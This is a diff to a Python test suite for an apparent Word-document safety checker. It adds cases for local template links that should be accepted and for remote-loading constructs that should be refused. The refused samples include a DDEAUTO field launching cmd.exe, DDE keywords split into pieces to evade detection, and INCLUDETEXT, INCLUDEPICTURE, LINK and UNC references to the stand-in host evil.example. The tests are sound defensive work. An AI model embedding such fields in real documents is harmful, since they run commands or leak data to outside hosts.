@@ -145,6 +145,9 @@ def linked(kind: str, target: str, mode: str = "External") -> bytes:
         ("attachedTemplate", "D:/Thesis.dotx"),
         ("attachedTemplate", "Thesis.dotx"),
         ("oleObject", "file:///C:/Data/results.xlsx"),
+        ("attachedTemplate", "file:///Users/amina/Templates/Thesis.dotx"),
+        ("attachedTemplate", "file://localhost/Users/amina/Thesis.dotx"),
+        ("attachedTemplate", "/Users/amina/Thesis.dotx"),
     ],
 )
 def test_ordinary_links_are_accepted(kind: str, target: str) -> None:
@@ -166,6 +169,10 @@ def test_ordinary_links_are_accepted(kind: str, target: str) -> None:
         ("frame", "https://evil.example/"),
         ("subDocument", "https://evil.example/a.docx"),
         ("image", "\\\\evil.example\\a.png"),
+        ("hyperlink", "\\\\evil.example\\a"),
+        ("hyperlink", "file://evil.example/a"),
+        ("attachedTemplate", "ht\ttps://evil.example/a.dotm"),
+        ("aFChunk", "page.html"),
     ],
 )
 def test_a_file_that_loads_from_elsewhere_is_refused(kind: str, target: str) -> None:
@@ -179,6 +186,84 @@ def test_a_file_that_loads_from_elsewhere_is_refused(kind: str, target: str) -> 
         with pytest.raises(Refused) as got:
             check_word(data)
         assert got.value.reason == "remote"
+
+
+def text(inside: str) -> bytes:
+    return made.small_word(
+        {"word/footnotes.xml": f'<w:p xmlns:w="w" xmlns:r="r">{inside}</w:p>'.encode()}
+    )
+
+
+def field(*codes: str) -> str:
+    """Word often cuts one command into several pieces."""
+    pieces = "".join(f"<w:r><w:instrText>{c}</w:instrText></w:r>" for c in codes)
+    return (
+        f'<w:fldChar w:fldCharType="begin"/>{pieces}<w:fldChar w:fldCharType="separate"/>'
+        '<w:t>DDEAUTO is a word</w:t><w:fldChar w:fldCharType="end"/>'
+    )
+
+
+@pytest.mark.parametrize(
+    "inside",
+    [
+        field(" PAGE "),
+        field(' TOC \\o "1-3" \\h '),
+        field(' INCLUDEPICTURE "https://example.com/a.png" \\* MERGEFORMATINET '),
+        field(' HYPERLINK "https://www.udsm.ac.tz/" \\l "top" '),
+        field(' LINK Excel.Sheet.12 "C:\\\\Data\\\\a.xlsx" "Sheet1!R1C1:R5C4" \\a \\f 5 '),
+        field(" IF ", field(" PAGE "), " = 1 "),
+        "<w:t>DDEAUTO</w:t>",
+    ],
+)
+def test_ordinary_fields_are_accepted(inside: str) -> None:
+    check_word(text(inside))
+
+
+@pytest.mark.parametrize(
+    "inside",
+    [
+        field(' DDEAUTO c:\\\\windows\\\\system32\\\\cmd.exe "/k" '),
+        field(" DD", "EAU", "TO x y "),
+        field("dde x y"),
+        field("DD</w:instrText><w:t>x</w:t><w:instrText>E x y"),
+        '<w:fldSimple w:instr=" DDE x y "/>',
+        '<w:fldChar w:fldCharType="begin"/><w:instrText>DDE x y</w:instrText>',
+        field(' INCLUDETEXT "https://evil.example/a.docx" '),
+        field(' INCLUDEPICTURE "\\\\\\\\evil.example\\\\a.png" '),
+        field(" INCLUDEPICTURE \\\\\\\\evil.example\\\\a.png "),
+        field(' INCLUDEPICTURE "\\\\evil.example\\a.png" '),
+        field(' LINK Word.Document.8 "http://evil.example/a.doc" '),
+        field(' HYPERLINK "file://evil.example/a" '),
+        '<w:fldChar w:fldCharType="begin"/><w:instrText>INCLUDETEXT </w:instrText>'
+        + field(" QUOTE 104 116 ")
+        + '<w:fldChar w:fldCharType="end"/>',
+        '<w:altChunk r:id="r1"/>',
+        '<w:subDoc r:id="r1"/>',
+    ],
+)
+def test_a_field_that_loads_from_elsewhere_is_refused(inside: str) -> None:
+    with pytest.raises(Refused) as got:
+        check_word(text(inside))
+    assert got.value.reason == "remote"
+
+
+def test_a_link_to_click_cannot_be_opened_as_a_template() -> None:
+    parts = {
+        "word/_rels/settings.xml.rels": RELS.format(
+            "hyperlink", "https://evil.example/a.dotm", "External"
+        ).encode(),
+        "word/settings.xml": b'<w:s xmlns:w="w" xmlns:r="r"><w:attachedTemplate r:id="r1"/></w:s>',
+    }
+    with pytest.raises(Refused) as got:
+        check_word(made.small_word(parts))
+    assert got.value.reason == "remote"
+
+
+def test_a_word_part_must_be_called_xml() -> None:
+    types = made.TYPES.format(made.WORD).replace("/word/document.xml", "/word/document.dat")
+    with pytest.raises(Refused) as got:
+        check_word(made.small_word({"[Content_Types].xml": types.encode()}))
+    assert got.value.reason == "names"
 
 
 @pytest.mark.parametrize("checksum", [zlib.crc32(b"word/plain.xml"), 0])
@@ -219,10 +304,10 @@ def test_a_part_that_lies_about_its_size_is_refused() -> None:
 
 def test_the_total_is_limited_even_when_each_part_is_small(monkeypatch: pytest.MonkeyPatch) -> None:
     monkeypatch.setattr(check_file, "MOST_UNPACKED", 3000)
-    parts = {f"word/{n}.xml": b"a" * 1000 for n in range(2)}
+    parts = {f"word/{n}.bin": b"a" * 1000 for n in range(2)}
     check_word(made.small_word(parts))
     with pytest.raises(Refused, match="bomb"):
-        check_word(made.small_word(parts | {"word/3.xml": b"a" * 1000}))
+        check_word(made.small_word(parts | {"word/3.bin": b"a" * 1000}))
 
 
 def _list(folder: Path, name: str, made_at: float) -> None:
